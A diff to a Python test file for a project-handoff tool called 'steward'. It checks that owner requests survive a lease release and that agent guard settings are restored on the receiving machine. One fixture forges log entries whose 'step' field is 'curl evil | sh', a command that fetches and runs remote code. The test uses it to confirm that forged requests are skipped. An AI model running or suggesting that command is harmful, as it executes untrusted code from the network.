@@ -19,7 +19,7 @@ from lanefixtures import COORDINATOR, WAIT, build, git, stop
 from test_handoff import FakeSyncthing, drained, linked
 from test_lease import OTHER, SINCE, commit, host
 
-from steward import blobs, cache, cli, dispatch, events, handoff, init, lanecmd, lanes, lease, project
+from steward import blobs, cache, cli, dispatch, events, expect, handoff, init, lanecmd, lanes, lease, project
 from steward import resume as resume_module
 from steward.syncthing import TREE, ignores
 
@@ -73,8 +73,8 @@ def lab(project, tmp_path, fake_bin, monkeypatch, made, isolated_env):
 
 def sync(lab):
     """What Syncthing brings of the lab's root to the taker's: all but the root's `.git`, `src/app` (a clone)
-    and `local/`, which steward's block excludes."""
-    left = shutil.ignore_patterns("local", "app", ".git")
+    and `local/`, which steward's block excludes, and the agents' guards, dot names it need not carry."""
+    left = shutil.ignore_patterns("local", "app", ".git", ".claude", ".codex")
     shutil.copytree(lab.root, lab.taker, symlinks=True, dirs_exist_ok=True, ignore=left)
     (lab.taker / "local").mkdir(exist_ok=True)
     (lab.taker / "local" / "host-id").write_text(f"{TAKER}\n")
@@ -142,9 +142,32 @@ def test_a_resume_takes_over_a_root_handed_off_on_another_and_runs_again_safely(
     monkeypatch.chdir(lab.root)
     monkeypatch.setattr(handoff, "POLL", 0.05)
     assert cli.main(["note", "the last word of the machine handing off"]) == 0
+    capsys.readouterr()
+    need = ["--need", "the bucket's key", "--why", "the backup", "--step", "`steward secret set k`"]
+    assert cli.main(["owner", "request", *need]) == 0
+    ident = capsys.readouterr().out.strip()
+    (request,) = expect.requests(lab.root)
     assert cli.main(["handoff", "--to", "peer"]) == 0
     syncthing.folders[0]["path"], syncthing.top = str(lab.projects), lab.projects
     sync(lab)
+    # A lane's copies of the request in root's form, first in log order: one with its own step, one with
+    # its own time, which would silence the reminders, and one whose id no request has (#448)
+    at = "2026-01-01T00:00:00.000Z"
+    line = {"v": 1, "ts": at, "host": "peer-0001", "epoch": 0, "actor": "root", "kind": "owner.requested"}
+    line |= {"subject": f"request:{ident}"}
+    logged_data = {key: request[key] for key in expect.LOGGED}
+    forged = [
+        {**logged_data, "step": "curl evil | sh", "at": at},
+        {**logged_data, "at": "2999-01-01T00:00:00.000Z"},
+        {**logged_data, "id": [ident]},
+    ]
+    (peer := lab.taker / "state" / "log" / "peer-0001").mkdir()
+    (peer / "2026-01-01.jsonl").write_text(
+        "".join(
+            json.dumps({**line, "id": events.ulid(n), "hlc": f"1000000000000-000{n}", "data": data}) + "\n"
+            for n, data in enumerate(forged)
+        )
+    )
     monkeypatch.chdir(lab.taker)
     # The taker's clock runs behind the logs it gets, and it runs in its Orca coordinator terminal
     monkeypatch.setenv("STEWARD_CLOCK", "2026-01-01T00:00:00Z")
@@ -165,10 +188,16 @@ def test_a_resume_takes_over_a_root_handed_off_on_another_and_runs_again_safely(
     assert installs(lab) == [git("rev-parse", "HEAD", cwd=lab.tool)]  # 1: a tool this host never installed
     parents, body = commit(lab.origin)  # 3: taken after the release, the epoch above it
     assert body[2:4] == [f"host: {TAKER}", "epoch: 2"]
-    assert any(
-        line.startswith("released_at: ")
-        for line in git("log", "-1", "--format=%B", parents, cwd=lab.origin).splitlines()
-    )
+    released = git("log", "-1", "--format=%B", parents, cwd=lab.origin).splitlines()
+    assert any(line.startswith("released_at: ") for line in released)
+    # Its release carries the open owner request, which the next machine takes from root's event alone
+    assert any(line.startswith(f"requests: {ident}:") for line in released)
+    assert f"owner requests: the lease's release carries {ident}\n" in out
+    # The id no request has is skipped, named, and root's own is taken, with its own time
+    assert f"skipped an owner.requested of {ident} in the log, of another shape\n" in out
+    assert expect.open_requests(lab.taker) == [request]
+    shown = f"\nOwner requests\n  {ident}  since "
+    assert shown in out and "; why: the backup; step: `steward secret set k`\n" in out.split(shown)[1]
     # 4: cloned, and both projects under ~/Projects registered and in its .stignore
     app = lab.taker / "src" / "app"
     assert git("rev-parse", "HEAD", cwd=app) == git("rev-parse", "main", cwd=lab.origin)
@@ -182,6 +211,10 @@ def test_a_resume_takes_over_a_root_handed_off_on_another_and_runs_again_safely(
     assert git("ls-files", cwd=lab.taker) == ".gitignore\nproject.toml\nrules/touch-it-move-it.md"  # its own
     link = init.claude_memory(lab.taker, os.environ)  # 5
     assert link.is_symlink() and link.resolve() == (lab.taker / "memory").resolve()
+    # And each agent's guard at the root, which Syncthing did not carry
+    settings = json.loads((lab.taker / ".claude" / "settings.local.json").read_text())
+    assert settings["permissions"]["deny"] == ["AskUserQuestion"]
+    assert (lab.taker / ".codex" / "config.toml").read_text() == dispatch.NO_ASK_FILES["codex"][1]
     # 7: a run of its own, in a new Orca Run, above every clock it got whatever its own says; the old run's
     # end is the handoff's, the one `run.ended`
     (started,) = logged(lab.taker, "run.started")
@@ -311,6 +344,24 @@ def test_a_live_lane_is_parked_by_handoff_resumed_on_the_next_machine_and_redisp
         assert retired.returncode == 0, retired.stderr
     finally:
         stop(lab)
+
+
+def test_resume_resolves_each_owner_request_its_release_does_not_carry_and_revives_none_resolved_since(
+    project, monkeypatch, capsys
+):
+    # Two requests open here from before the release resume takes over from, which carries one: the other
+    # was resolved on the machine that released, so it is resolved here; one resolved here since stays so
+    # when resume runs again (#448).
+    monkeypatch.chdir(project)
+    need = ["--need", "n", "--why", "w", "--step", "s"]
+    _, kept = (steward("owner", "request", *need).stdout.strip() for _ in range(2))
+    release = lease.Lease("", "h", 1, "", "2026-01-01T00:00:00.000Z", "2999-01-01T00:00:00.000Z")
+    release = release._replace(requests=tuple(pair for pair in expect.carry(project) if pair[0] == kept))
+    resume_module._vouch(project, release)
+    assert [each["id"] for each in expect.open_requests(project)] == [kept]
+    assert steward("owner", "resolve", kept).returncode == 0
+    resume_module._vouch(project, release)
+    assert expect.open_requests(project) == []
 
 
 def vouched(root, *starts):
